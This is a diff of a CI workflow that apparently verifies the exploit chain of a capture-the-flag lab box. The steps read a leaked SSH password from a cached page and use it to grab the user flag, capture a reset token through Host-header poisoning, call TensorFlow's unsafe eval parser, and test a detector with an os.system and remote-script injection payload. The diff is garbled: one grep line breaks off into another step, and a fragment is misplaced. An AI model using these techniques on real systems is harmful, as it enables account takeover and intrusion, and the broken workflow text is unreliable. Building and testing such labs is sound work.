@@ -97,6 +97,63 @@ jobs:
           curl -fsS -H 'Host: forgot.trytopwn.test' -H "Cookie: session=$admin_cookie" \
             http://127.0.0.1:18080/admin_tickets -o /tmp/forgot-admin-tickets.html
           grep -q 'Infrastructure access review' /tmp/forgot-admin-tickets.html
+      - name: Verify recovered SSH credential and User Flag
+        run: |
+          set -euo pipefail
+          diego_password="$(python3 -c 'import re; s=open("/tmp/forgot-cache-body").read(); m=re.search(r"diego / ([^< ]+)", s); print(m.group(1) if m else "")')"
+          test -n "$diego_password"
+          sudo apt-get update -qq
+          sudo apt-get install -y -qq sshpass
+          sshpass -p "$diego_password" ssh -p 12222 \
+            -o StrictHostKeyChecking=no \
+            -o UserKnownHostsFile=/dev/null \
+            diego@127.0.0.1 'cat /home/diego/user.txt' > /tmp/forgot-user-flag
+          grep -Eq '^TTP\\{[a-z0-9]+\\}        run: |
+          set -euo pipefail
+          docker exec -d forgot-ci sh -c 'nohup python3.8 -m http.server 18080 --bind 127.0.0.1 >/tmp/forgot-reset-callback.log 2>&1 &'
+          curl -fsS -H 'Host: 127.0.0.1:18080' \
+            'http://127.0.0.1:18080/forgot?username=robert-dev-10090' >/tmp/forgot-reset-response
+          grep -q 'Password reset link has been sent' /tmp/forgot-reset-response
+          for attempt in $(seq 1 45); do
+            if docker exec forgot-ci grep -q 'GET /reset?token=' /tmp/forgot-reset-callback.log; then break; fi
+            sleep 1
+          done
+          reset_path="$(docker exec forgot-ci sed -n 's/.*"GET \(\/reset?token=[^ ]*\) HTTP\/.*/\1/p' /tmp/forgot-reset-callback.log | tail -n 1)"
+          test -n "$reset_path"
+          curl -fsS -H 'Host: forgot.trytopwn.test' -X POST \
+            --data-urlencode 'password=not-known-to-player' \
+            --data-urlencode 'confirm=not-known-to-player' \
+            "http://127.0.0.1:18080${reset_path}" | grep -q 'Password updated'
+      - name: Verify vulnerable TensorFlow parser and ML gate
+        run: |
+          docker exec forgot-ci /opt/forgot/venv/bin/python - <<'PY'
+          from tensorflow.python.tools.saved_model_cli import preprocess_input_exprs_arg_string
+          result = preprocess_input_exprs_arg_string("answer=40+2", safe=False)
+          assert result["answer"] == 42, result
+          import pickle
+          import numpy as np
+          import sys
+          sys.path.insert(0, "/opt/forgot/scripts")
+          from ml_features import feature_vector
+          names = ["DecisionTreeClassifier.sav","SVC.sav","GaussianNB.sav","KNeighborsClassifier.sav","RandomForestClassifier.sav","MLPClassifier.sav"]
+          value = "hello=exec(\"\"\"import os; os.system('id')\"\"\");#<script src='http://example.test/xss.js'></script>"
+          X = np.asarray([feature_vector(value)], dtype=np.float64)
+          assert X.shape == (1, 26), X.shape
+          models = [pickle.load(open("/opt/security/lib/"+name,"rb")) for name in names]
+          predictions = [int(model.predict(X)[0]) for model in models]
+          score = sum(w*p for w,p in zip((.175,.15,.05,.075,.25,.30),predictions))
+          assert score >= .5, (score,predictions)
+          print("TensorFlow parser import and Doc2Vec six-model malicious-score gate passed:", score)
+          PY
+      - name: Record image and runtime metrics
+        run: |
+          docker image inspect ttp-forgot:ci --format 'image_bytes={{.Size}}'
+          docker stats --no-stream --format 'memory={{.MemUsage}} pids={{.PIDs}}' forgot-ci
+          docker logs forgot-ci
+      - name: Cleanup
+        if: always()
+        run: docker rm -f forgot-ci || true
+ /tmp/forgot-user-flag
       - name: Verify Host-header reset visitor and token callback
         run: |
           set -euo pipefail
